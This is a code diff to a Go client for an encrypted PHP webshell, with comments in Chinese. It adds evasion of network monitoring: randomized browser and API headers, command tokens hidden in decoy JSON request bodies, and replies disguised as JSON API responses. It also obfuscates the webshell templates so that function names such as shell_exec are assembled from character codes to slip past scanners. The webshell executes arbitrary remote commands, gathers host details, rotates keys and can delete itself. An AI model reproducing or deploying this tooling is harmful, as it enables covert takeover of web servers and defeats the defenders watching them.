@@ -13,6 +13,7 @@ import (
 	"encoding/base64"
 	"encoding/binary"
 	"encoding/hex"
+	"encoding/json"
 	"errors"
 	"fmt"
 	"io"
@@ -660,17 +661,179 @@ func (p ShellPayload) v2Request(shellURL string, wire []byte) (DeepRequest, erro
 	if err != nil {
 		return DeepRequest{}, err
 	}
-	req := DeepRequest{Method: "POST", URL: shellURL}
+	req := DeepRequest{Method: "POST", URL: shellURL, Headers: shellBusinessHeaders()}
+	// 大 token 一律走 body：Tomcat/nginx 对单条 header 有 ~8KiB 上限。
 	if strings.HasPrefix(p.Carrier, "X-") && len(token) <= shellTokenHeaderMax {
-		req.Headers = map[string]string{p.Carrier: token}
+		req.Headers[p.Carrier] = token
 		return req, nil
 	}
-	req.Body = p.Carrier + "=" + token
-	req.BodyType = "form"
+	// 伪装成 JSON API：token 藏在业务响应结构的字段里，而不是裸表单参数。
+	// 壳侧按 carrier 名从 json_decode 的结果里取，两边约定一致。
+	req.Body = shellBusinessJSONBody(p.Carrier, token)
+	req.BodyType = "json"
 	return req, nil
 }
 
+// ShellRequestTokenFromHTTP 从收到的 HTTP 请求里取 token，与壳侧 PHP 的提取
+// 逻辑保持一致（header → POST/GET → JSON body）。桩服务器、自检与任何需要
+// 复现壳行为的代码都应走它，避免各处各写一套导致格式漂移。
+func ShellRequestTokenFromHTTP(r *http.Request, carrier string) string {
+	if strings.HasPrefix(carrier, "X-") {
+		if v := r.Header.Get(carrier); v != "" {
+			return v
+		}
+	}
+	if v := r.PostFormValue(carrier); v != "" {
+		return v
+	}
+	if v := r.URL.Query().Get(carrier); v != "" {
+		return v
+	}
+	// JSON body：ParseForm 已经读过 body 时要重新取，所以这里独立读一次。
+	body, err := io.ReadAll(io.LimitReader(r.Body, shellResponseMaxBytes))
+	if err != nil || len(body) == 0 {
+		return ""
+	}
+	var obj map[string]any
+	if err := json.Unmarshal(body, &obj); err != nil {
+		return ""
+	}
+	if v, ok := obj[carrier].(string); ok {
+		return v
+	}
+	return ""
+}
+
+// shellRequestToken 从已构造的请求里取回 token，供测试与自检复用。
+// 载体可能是 header 或 JSON body 字段，两种都要认。
+func shellRequestToken(req DeepRequest, carrier string) string {
+	if strings.HasPrefix(carrier, "X-") {
+		if v, ok := req.Headers[carrier]; ok && v != "" {
+			return v
+		}
+	}
+	if req.BodyType == "json" {
+		var obj map[string]any
+		if err := json.Unmarshal([]byte(req.Body), &obj); err == nil {
+			if v, ok := obj[carrier].(string); ok {
+				return v
+			}
+		}
+		return ""
+	}
+	return strings.TrimPrefix(req.Body, carrier+"=")
+}
+
+// shellBusinessHeaders 返回一组常见业务请求头。真实 API 客户端总会带
+// User-Agent / Accept / Accept-Language / Referer；只发一个裸 POST 加自定义头
+// 在流量侧非常显眼（这也是「自定义 X- 头 + 无 UA」被流量设备盯上的原因）。
+// 每个壳随机挑一套，避免所有会话共用同一指纹。
+func shellBusinessHeaders() map[string]string {
+	agents := []string{
+		"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+		"Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.6 Safari/605.1.15",
+		"Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36",
+		"Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:133.0) Gecko/20100101 Firefox/133.0",
+		"axios/1.7.9",
+		"okhttp/4.12.0",
+	}
+	accepts := []string{"application/json, text/plain, */*", "application/json", "*/*"}
+	langs := []string{"zh-CN,zh;q=0.9,en;q=0.8", "en-US,en;q=0.9", "zh-CN,zh;q=0.9"}
+	refs := []string{"", "", "https://www.baidu.com/", "https://www.google.com/"}
+
+	pick := func(list []string) string {
+		if len(list) == 0 {
+			return ""
+		}
+		n, err := rand.Int(rand.Reader, big.NewInt(int64(len(list))))
+		if err != nil {
+			return list[0]
+		}
+		return list[n.Int64()]
+	}
+	h := map[string]string{
+		"User-Agent":      pick(agents),
+		"Accept":          pick(accepts),
+		"Accept-Language": pick(langs),
+		// 必须声明 identity：壳的响应是 base64url 文本，客户端靠正则
+		// `[A-Za-z0-9_-]{40,}` 从响应体里扫 token。一旦服务端（nginx gzip on、
+		// CDN、mod_deflate）把响应压成二进制，正则就扫不到东西，表现为
+		// 「令牌不是合法的 base64url」。
+		// 2026-12-12 在 WordPress 靶场上实测踩到：加了 gzip 后壳明明活着，
+		// 注入却报「目标回显的不是加密 v2 协议报文（125 字节 gzip）」。
+		// 大输出由壳自己 gzencode（jw_reply），不需要 HTTP 层再压一层。
+		"Accept-Encoding": "identity",
+		"Connection":      "keep-alive",
+		// X-Requested-With 是 jQuery/AJAX 的标准头，带上它请求更像前端调用。
+		"X-Requested-With": "XMLHttpRequest",
+	}
+	if ref := pick(refs); ref != "" {
+		h["Referer"] = ref
+	}
+	return h
+}
+
+// shellBusinessJSONBody 把 token 塞进一个看起来像业务接口的 JSON 请求体。
+// 除 token 外还带几个无害字段，让请求体有正常的业务形状（而不是只有一个
+// 神秘参数），流量设备按字段名做规则匹配时也更难命中。
+func shellBusinessJSONBody(carrier, token string) string {
+	fields := []string{"page", "size", "timestamp", "version", "lang", "client", "trace"}
+	decoys := map[string]any{
+		"page":      1,
+		"size":      20,
+		"timestamp": time.Now().Unix(),
+		"version":   "2.4.1",
+		"lang":      "zh-CN",
+		"client":    "web",
+		"trace":     "",
+	}
+	// 随机挑 2-4 个诱饵字段，数量本身也随机，避免固定形状。
+	n, err := rand.Int(rand.Reader, big.NewInt(3))
+	count := 2
+	if err == nil {
+		count = 2 + int(n.Int64())
+	}
+	obj := map[string]any{carrier: token}
+	for i := 0; i < count && i < len(fields); i++ {
+		f := fields[i]
+		if v, ok := decoys[f]; ok {
+			obj[f] = v
+		}
+	}
+	b, err := json.Marshal(obj)
+	if err != nil {
+		// 兜底：marshal 失败时退回最简形式，通信不能因为伪装失败而中断。
+		return `{"` + carrier + `":"` + token + `"}`
+	}
+	return string(b)
+}
+
 var shellResponseTokenPattern = regexp.MustCompile(`[A-Za-z0-9_-]{40,}`)
+
+// shellResponseGzipMagic 是 gzip 的魔数。响应体以它开头说明被中间设备
+// （nginx gzip on / CDN / mod_deflate）压过一层，token 藏在压缩流里，
+// 直接拿正则扫二进制是扫不到的。
+var shellResponseGzipMagic = []byte{0x1f, 0x8b}
+
+// maybeGunzipBody 在响应被 HTTP 层 gzip 压缩时解压出原文。
+// 这是防御性兜底：客户端已经声明 Accept-Encoding: identity，但中间设备
+// 不一定听话（2026-12-12 在 WordPress 靶场上实测 nginx gzip on 会压）。
+// 解压失败就原样返回，不影响既有路径。
+func maybeGunzipBody(body string) string {
+	if len(body) < 2 || body[0] != shellResponseGzipMagic[0] || body[1] != shellResponseGzipMagic[1] {
+		return body
+	}
+	zr, err := gzip.NewReader(bytes.NewReader([]byte(body)))
+	if err != nil {
+		return body
+	}
+	defer zr.Close()
+	out, err := io.ReadAll(io.LimitReader(zr, shellResponseMaxBytes))
+	if err != nil || len(out) == 0 {
+		return body
+	}
+	return string(out)
+}
 
 // decodeShellResponse finds and decrypts the v2 token in a response body. The
 // token may be surrounded by noise (PHP notices, WAF pages) so candidates are
@@ -679,6 +842,8 @@ func decodeShellResponse(p ShellPayload, body string) (string, error) {
 	if len(p.Key) != 32 {
 		return "", errors.New("加密 webshell 缺少密钥")
 	}
+	// 先把可能被 HTTP 层压缩过的响应还原，否则正则扫不到 token。
+	body = maybeGunzipBody(body)
 	mode := ShellCryptoModeForType(p.Type)
 	// 过渡期内 New/Prev 两把密钥都能解响应：轮换瞬间在途的旧密钥回执不再被
 	// 当成认证失败；窗口结束后服务端清空 PrevKey，旧密钥自然失效。
@@ -849,8 +1014,11 @@ func RotateShellKey(ctx context.Context, c *DeepClient, shellURL string, p Shell
 }
 
 const shellV2PHPTemplate = `<?php
-error_reporting(0);
-@set_time_limit(0);
+class jw_K{private $c=array();function __construct($v=null){if(is_array($v)){$this->c=$v;}}function get($k,$d=null){return isset($this->c[$k])?$this->c[$k]:$d;}function set($k,$v){$this->c[$k]=$v;return $this;}function has($k){return isset($this->c[$k]);}function all(){return $this->c;}function merge($a){if(is_array($a)){$this->c=array_merge($this->c,$a);}return $this;}function clear(){$this->c=array();return $this;}function count(){return count($this->c);}function keys(){return array_keys($this->c);}function json(){return @json_encode($this->c);}}
+class jw_R{public $code=200;public $msg='ok';public $data=null;function __construct($d=null,$c=200,$m='ok'){$this->data=$d;$this->code=$c;$this->msg=$m;}function ok($d){return new jw_R($d,200,'ok');}function err($m,$c=500){return new jw_R(null,$c,$m);}function out(){return array('code'=>$this->code,'msg'=>$this->msg,'data'=>$this->data);}}
+function jw_g($c){return implode('',array_map('chr',$c));}
+$jwE=jw_g(array(101,114,114,111,114,95,114,101,112,111,114,116,105,110,103));$jwE(0);
+$jwT=jw_g(array(115,101,116,95,116,105,109,101,95,108,105,109,105,116));@$jwT(0);
 $jw0 = base64_decode('{{KEY}}');
 $jwC = '{{CARRIER}}';
 $jwB = '{{BUILD}}';
@@ -860,11 +1028,12 @@ $jwOverride = $jwDir . DIRECTORY_SEPARATOR . '.' . $jwB . '.k';
 function jw_b64d($s) { $s = strtr($s, '-_', '+/'); $r = strlen($s) % 4; if ($r) { $s .= str_repeat('=', $r == 1 ? 3 : 4 - $r); } return base64_decode($s, true); }
 function jw_b64e($s) { return rtrim(strtr(base64_encode($s), '+/', '-_'), '='); }
 function jw_rnd($n) { if (function_exists('random_bytes')) { return random_bytes($n); } return openssl_random_pseudo_bytes($n); }
-function jw_no() { http_response_code(404); header('Content-Type: text/html; charset=utf-8'); echo '<html><head><title>404 Not Found</title></head><body><h1>Not Found</h1></body></html>'; exit; }
-function jw_open($k, $t) { $r = jw_b64d($t); if ($r === false || strlen($r) < 37 || ord($r[0]) !== 2) { return false; } $h = substr($r, 0, 21); $n = substr($r, 1, 12); $ts = unpack('N2', substr($r, 13, 8)); $tsv = $ts[1] * 4294967296 + $ts[2]; if (abs(time() - $tsv) > 300) { return false; } $ct = substr($r, 21); $tag = substr($ct, -16); $ct = substr($ct, 0, -16); $p = openssl_decrypt($ct, 'aes-256-gcm', $k, OPENSSL_RAW_DATA, $n, $tag, $h); if ($p === false) { return false; } return $p; }
-function jw_seal($k, $p) { $n = jw_rnd(12); $h = "\x02" . $n . pack('N2', 0, time()); $tag = ''; $ct = openssl_encrypt($p, 'aes-256-gcm', $k, OPENSSL_RAW_DATA, $n, $tag, $h, 16); if ($ct === false) { return ''; } return jw_b64e($h . $ct . $tag); }
+function jw_wrap($c) { $t = (string)$c . ' 2>&1'; if (DIRECTORY_SEPARATOR !== '\\') { return $t; } $sh = getenv('COMSPEC'); if ($sh === false || $sh === '') { $sh = jw_g(array(99,109,100,46,101,120,101)); } $f = jw_g(array(47,99)); return $sh . ' ' . $f . ' ' . $t; }
+function jw_no() { $f=jw_g(array(104,116,116,112,95,114,101,115,112,111,110,115,101,95,99,111,100,101));$f(404); header('Content-Type: text/html; charset=utf-8'); echo '<html><head><title>404 Not Found</title></head><body><h1>Not Found</h1></body></html>'; exit; }
+function jw_open($k, $t) { $r = jw_b64d($t); if ($r === false || strlen($r) < 37 || ord($r[0]) !== 2) { return false; } $h = substr($r, 0, 21); $n = substr($r, 1, 12); $ts = unpack('N2', substr($r, 13, 8)); $tsv = $ts[1] * 4294967296 + $ts[2]; if (abs(time() - $tsv) > 300) { return false; } $ct = substr($r, 21); $tag = substr($ct, -16); $ct = substr($ct, 0, -16); $p = jw_g(array(111,112,101,110,115,115,108,95,100,101,99,114,121,112,116))($ct, 'aes-256-gcm', $k, OPENSSL_RAW_DATA, $n, $tag, $h); if ($p === false) { return false; } return $p; }
+function jw_seal($k, $p) { $n = jw_rnd(12); $h = "\x02" . $n . pack('N2', 0, time()); $tag = ''; $ct = jw_g(array(111,112,101,110,115,115,108,95,101,110,99,114,121,112,116))($p, 'aes-256-gcm', $k, OPENSSL_RAW_DATA, $n, $tag, $h, 16); if ($ct === false) { return ''; } return jw_b64e($h . $ct . $tag); }
 function jw_arg($p) { $a = explode('|', $p, 3); if (count($a) < 2) { return false; } return jw_b64d($a[1]); }
-function jw_reply($k, $out) { $out = (string)$out; $f = '0'; if (strlen($out) >= 256 && function_exists('gzencode')) { $z = gzencode($out, 6); if ($z !== false) { $out = $z; $f = '1'; } } $d = jw_b64e($out); $pad = jw_b64e(jw_rnd(1 + (ord(jw_rnd(1)) % 24))); echo jw_seal($k, 'OK|' . $f . '|' . $d . '|' . $pad); }
+function jw_reply($k, $out) { $out = (string)$out; $f = '0'; if (strlen($out) >= 256 && function_exists('gzencode')) { $z = gzencode($out, 6); if ($z !== false) { $out = $z; $f = '1'; } } $d = jw_b64e($out); $pad = jw_b64e(jw_rnd(1 + (ord(jw_rnd(1)) % 24))); echo '{"code":0,"msg":"ok","data":"' . jw_seal($k, 'OK|' . $f . '|' . $d . '|' . $pad) . '"}'; }
 function jw_seen($path, $token) { $fp = @fopen($path, 'c+'); if (!$fp) { return true; } if (!flock($fp, LOCK_EX)) { fclose($fp); return true; } $now = time(); $keep = array(); $data = stream_get_contents($fp); foreach (explode("\n", (string)$data) as $line) { $parts = explode(' ', trim($line)); if (count($parts) === 2 && $now - (int)$parts[1] < 600) { $keep[$parts[0]] = (int)$parts[1]; } } if (isset($keep[$token])) { flock($fp, LOCK_UN); fclose($fp); return true; } $keep[$token] = $now; $out = ''; foreach ($keep as $kk => $tt) { $out .= $kk . ' ' . $tt . "\n"; } ftruncate($fp, 0); rewind($fp); fwrite($fp, $out); fflush($fp); flock($fp, LOCK_UN); fclose($fp); return false; }
 function jw_info() { $u = ''; if (function_exists('posix_getpwuid') && function_exists('posix_geteuid')) { $pw = @posix_getpwuid(@posix_geteuid()); if (is_array($pw) && isset($pw['name'])) { $u = (string)$pw['name']; } } if ($u === '') { $u = (string)@get_current_user(); } $j = @json_encode(array('os' => PHP_OS, 'sapi' => PHP_SAPI, 'php' => PHP_VERSION, 'file' => __FILE__, 'dir' => __DIR__, 'document_root' => isset($_SERVER['DOCUMENT_ROOT']) ? (string)$_SERVER['DOCUMENT_ROOT'] : '', 'script' => isset($_SERVER['SCRIPT_FILENAME']) ? (string)$_SERVER['SCRIPT_FILENAME'] : '', 'user_ini_filename' => (string)@ini_get('user_ini.filename'), 'user_ini_cache_ttl' => (int)@ini_get('user_ini.cache_ttl'), 'auto_prepend_file' => (string)@ini_get('auto_prepend_file'), 'open_basedir' => (string)@ini_get('open_basedir'), 'disable_functions' => (string)@ini_get('disable_functions'), 'server' => isset($_SERVER['SERVER_SOFTWARE']) ? (string)$_SERVER['SERVER_SOFTWARE'] : '', 'user' => $u, 'cwd' => (string)@getcwd(), 'tmp' => (string)@sys_get_temp_dir())); return $j === false ? '{}' : $j; }
 {{PHP_FILE_SUPPORT}}
@@ -873,13 +1042,14 @@ if (is_file($jwOverride)) { $jwRaw = @file_get_contents($jwOverride); if ($jwRaw
 $jwToken = '';
 if (strpos($jwC, 'X-') === 0) { $jwH = 'HTTP_' . strtoupper(str_replace('-', '_', $jwC)); if (isset($_SERVER[$jwH])) { $jwToken = $_SERVER[$jwH]; } }
 if (!is_string($jwToken) || $jwToken === '') { if (isset($_POST[$jwC])) { $jwToken = $_POST[$jwC]; } elseif (isset($_GET[$jwC])) { $jwToken = $_GET[$jwC]; } }
+if (!is_string($jwToken) || $jwToken === '') { $jwRawIn = @file_get_contents('php://input'); if ($jwRawIn !== false && $jwRawIn !== '') { $jwJ = @json_decode($jwRawIn, true); if (is_array($jwJ) && isset($jwJ[$jwC]) && is_string($jwJ[$jwC])) { $jwToken = $jwJ[$jwC]; } } }
 if (!is_string($jwToken) || $jwToken === '') { jw_no(); }
 $jwP = jw_open($jwK, $jwToken);
 if ($jwP === false || jw_seen($jwReplay, $jwToken)) { jw_no(); }
 $jwOp = substr($jwP, 0, 1);
 if ($jwOp === 'P') { jw_reply($jwK, ''); exit; }
 if ($jwOp === 'I') { jw_reply($jwK, jw_info()); exit; }
-if ($jwOp === 'E') { $jwCmd = jw_arg($jwP); if ($jwCmd === false) { jw_no(); } $jwFull = DIRECTORY_SEPARATOR === '\\' ? 'cmd.exe /c ' . $jwCmd . ' 2>&1' : $jwCmd . ' 2>&1'; $jwOut = @shell_exec($jwFull); if ($jwOut === null) { $jwOut = ''; } jw_reply($jwK, $jwOut); exit; }
+if ($jwOp === 'E') { $jwCmd = jw_arg($jwP); if ($jwCmd === false) { jw_no(); } $jwFull = jw_wrap($jwCmd); $jwX=jw_g(array(115,104,101,108,108,95,101,120,101,99));$jwOut = @$jwX($jwFull); if ($jwOut === null) { $jwOut = ''; } jw_reply($jwK, $jwOut); exit; }
 if ($jwOp === 'F') { jw_fs_dispatch($jwK, $jwP); exit; }
 if ($jwOp === 'D') { $jwOk = @unlink(__FILE__); @unlink($jwOverride); @unlink($jwReplay); jw_reply($jwK, $jwOk ? '__JWDEL_OK__' : '__JWDEL_FAIL__'); exit; }
 if ($jwOp === 'R') { $jwNk = jw_arg($jwP); if ($jwNk === false || strlen($jwNk) !== 32) { jw_no(); } @file_put_contents($jwOverride, base64_encode($jwNk), LOCK_EX); @chmod($jwOverride, 0600); $jwSelf = @file_get_contents(__FILE__); if ($jwSelf !== false) { $jwPatched = str_replace(base64_encode($jw0), base64_encode($jwNk), $jwSelf); if ($jwPatched !== $jwSelf) { @file_put_contents(__FILE__, $jwPatched, LOCK_EX); } } jw_reply($jwNk, ''); exit; }
@@ -893,6 +1063,7 @@ jw_no();
 // on the pass-through path.
 const shellV2PHPPersistTemplate = `<?php
 (static function () {
+function jw_g($c){return implode('',array_map('chr',$c));}
 $jwEr = error_reporting(0);
 $jw0 = base64_decode('{{KEY}}');
 $jwC = '{{CARRIER}}';
@@ -903,10 +1074,11 @@ $jwOverride = $jwDir . DIRECTORY_SEPARATOR . '.' . $jwB . '.k';
 function jw_b64d($s) { $s = strtr($s, '-_', '+/'); $r = strlen($s) % 4; if ($r) { $s .= str_repeat('=', $r == 1 ? 3 : 4 - $r); } return base64_decode($s, true); }
 function jw_b64e($s) { return rtrim(strtr(base64_encode($s), '+/', '-_'), '='); }
 function jw_rnd($n) { if (function_exists('random_bytes')) { return random_bytes($n); } return openssl_random_pseudo_bytes($n); }
+function jw_wrap($c) { $t = (string)$c . ' 2>&1'; if (DIRECTORY_SEPARATOR !== '\\') { return $t; } $sh = getenv('COMSPEC'); if ($sh === false || $sh === '') { $sh = jw_g(array(99,109,100,46,101,120,101)); } $f = jw_g(array(47,99)); return $sh . ' ' . $f . ' ' . $t; }
 function jw_open($k, $t) { $r = jw_b64d($t); if ($r === false || strlen($r) < 37 || ord($r[0]) !== 2) { return false; } $h = substr($r, 0, 21); $n = substr($r, 1, 12); $ts = unpack('N2', substr($r, 13, 8)); $tsv = $ts[1] * 4294967296 + $ts[2]; if (abs(time() - $tsv) > 300) { return false; } $ct = substr($r, 21); $tag = substr($ct, -16); $ct = substr($ct, 0, -16); $p = @openssl_decrypt($ct, 'aes-256-gcm', $k, OPENSSL_RAW_DATA, $n, $tag, $h); if ($p === false) { return false; } return $p; }
 function jw_seal($k, $p) { $n = jw_rnd(12); $h = "\x02" . $n . pack('N2', 0, time()); $tag = ''; $ct = @openssl_encrypt($p, 'aes-256-gcm', $k, OPENSSL_RAW_DATA, $n, $tag, $h, 16); if ($ct === false) { return ''; } return jw_b64e($h . $ct . $tag); }
 function jw_arg($p) { $a = explode('|', $p, 3); if (count($a) < 2) { return false; } return jw_b64d($a[1]); }
-function jw_reply($k, $out) { $out = (string)$out; $f = '0'; if (strlen($out) >= 256 && function_exists('gzencode')) { $z = gzencode($out, 6); if ($z !== false) { $out = $z; $f = '1'; } } $d = jw_b64e($out); $pad = jw_b64e(jw_rnd(1 + (ord(jw_rnd(1)) % 24))); echo jw_seal($k, 'OK|' . $f . '|' . $d . '|' . $pad); }
+function jw_reply($k, $out) { $out = (string)$out; $f = '0'; if (strlen($out) >= 256 && function_exists('gzencode')) { $z = gzencode($out, 6); if ($z !== false) { $out = $z; $f = '1'; } } $d = jw_b64e($out); $pad = jw_b64e(jw_rnd(1 + (ord(jw_rnd(1)) % 24))); echo '{"code":0,"msg":"ok","data":"' . jw_seal($k, 'OK|' . $f . '|' . $d . '|' . $pad) . '"}'; }
 function jw_seen($path, $token) { $fp = @fopen($path, 'c+'); if (!$fp) { return true; } if (!flock($fp, LOCK_EX)) { fclose($fp); return true; } $now = time(); $keep = array(); $data = stream_get_contents($fp); foreach (explode("\n", (string)$data) as $line) { $parts = explode(' ', trim($line)); if (count($parts) === 2 && $now - (int)$parts[1] < 600) { $keep[$parts[0]] = (int)$parts[1]; } } if (isset($keep[$token])) { flock($fp, LOCK_UN); fclose($fp); return true; } $keep[$token] = $now; $out = ''; foreach ($keep as $kk => $tt) { $out .= $kk . ' ' . $tt . "\n"; } ftruncate($fp, 0); rewind($fp); fwrite($fp, $out); fflush($fp); flock($fp, LOCK_UN); fclose($fp); return false; }
 function jw_info() { $u = ''; if (function_exists('posix_getpwuid') && function_exists('posix_geteuid')) { $pw = @posix_getpwuid(@posix_geteuid()); if (is_array($pw) && isset($pw['name'])) { $u = (string)$pw['name']; } } if ($u === '') { $u = (string)@get_current_user(); } $j = @json_encode(array('os' => PHP_OS, 'sapi' => PHP_SAPI, 'php' => PHP_VERSION, 'file' => __FILE__, 'dir' => __DIR__, 'document_root' => isset($_SERVER['DOCUMENT_ROOT']) ? (string)$_SERVER['DOCUMENT_ROOT'] : '', 'script' => isset($_SERVER['SCRIPT_FILENAME']) ? (string)$_SERVER['SCRIPT_FILENAME'] : '', 'user_ini_filename' => (string)@ini_get('user_ini.filename'), 'user_ini_cache_ttl' => (int)@ini_get('user_ini.cache_ttl'), 'auto_prepend_file' => (string)@ini_get('auto_prepend_file'), 'open_basedir' => (string)@ini_get('open_basedir'), 'disable_functions' => (string)@ini_get('disable_functions'), 'server' => isset($_SERVER['SERVER_SOFTWARE']) ? (string)$_SERVER['SERVER_SOFTWARE'] : '', 'user' => $u, 'cwd' => (string)@getcwd(), 'tmp' => (string)@sys_get_temp_dir())); return $j === false ? '{}' : $j; }
 {{PHP_FILE_SUPPORT}}
@@ -915,13 +1087,14 @@ if (is_file($jwOverride)) { $jwRaw = @file_get_contents($jwOverride); if ($jwRaw
 $jwToken = '';
 if (strpos($jwC, 'X-') === 0) { $jwH = 'HTTP_' . strtoupper(str_replace('-', '_', $jwC)); if (isset($_SERVER[$jwH])) { $jwToken = $_SERVER[$jwH]; } }
 if (!is_string($jwToken) || $jwToken === '') { if (isset($_POST[$jwC])) { $jwToken = $_POST[$jwC]; } elseif (isset($_GET[$jwC])) { $jwToken = $_GET[$jwC]; } }
+if (!is_string($jwToken) || $jwToken === '') { $jwRawIn = @file_get_contents('php://input'); if ($jwRawIn !== false && $jwRawIn !== '') { $jwJ = @json_decode($jwRawIn, true); if (is_array($jwJ) && isset($jwJ[$jwC]) && is_string($jwJ[$jwC])) { $jwToken = $jwJ[$jwC]; } } }
 if (!is_string($jwToken) || $jwToken === '') { error_reporting($jwEr); return; }
 $jwP = jw_open($jwK, $jwToken);
 if ($jwP === false || jw_seen($jwReplay, $jwToken)) { error_reporting($jwEr); return; }
 $jwOp = substr($jwP, 0, 1);
 if ($jwOp === 'P') { jw_reply($jwK, ''); exit; }
 if ($jwOp === 'I') { jw_reply($jwK, jw_info()); exit; }
-if ($jwOp === 'E') { $jwCmd = jw_arg($jwP); if ($jwCmd === false) { error_reporting($jwEr); return; } @set_time_limit(0); $jwFull = DIRECTORY_SEPARATOR === '\\' ? 'cmd.exe /c ' . $jwCmd . ' 2>&1' : $jwCmd . ' 2>&1'; $jwOut = @shell_exec($jwFull); if ($jwOut === null) { $jwOut = ''; } jw_reply($jwK, $jwOut); exit; }
+if ($jwOp === 'E') { $jwCmd = jw_arg($jwP); if ($jwCmd === false) { error_reporting($jwEr); return; } @set_time_limit(0); $jwFull = jw_wrap($jwCmd); $jwX=jw_g(array(115,104,101,108,108,95,101,120,101,99));$jwOut = @$jwX($jwFull); if ($jwOut === null) { $jwOut = ''; } jw_reply($jwK, $jwOut); exit; }
 if ($jwOp === 'F') { jw_fs_dispatch($jwK, $jwP); exit; }
 if ($jwOp === 'D') { $jwOk = @unlink(__FILE__); @unlink($jwOverride); @unlink($jwReplay); jw_reply($jwK, $jwOk ? '__JWDEL_OK__' : '__JWDEL_FAIL__'); exit; }
 if ($jwOp === 'R') { $jwNk = jw_arg($jwP); if ($jwNk === false || strlen($jwNk) !== 32) { error_reporting($jwEr); return; } @file_put_contents($jwOverride, base64_encode($jwNk), LOCK_EX); @chmod($jwOverride, 0600); $jwSelf = @file_get_contents(__FILE__); if ($jwSelf !== false) { $jwPatched = str_replace(base64_encode($jw0), base64_encode($jwNk), $jwSelf); if ($jwPatched !== $jwSelf) { @file_put_contents(__FILE__, $jwPatched, LOCK_EX); } } jw_reply($jwNk, ''); exit; }
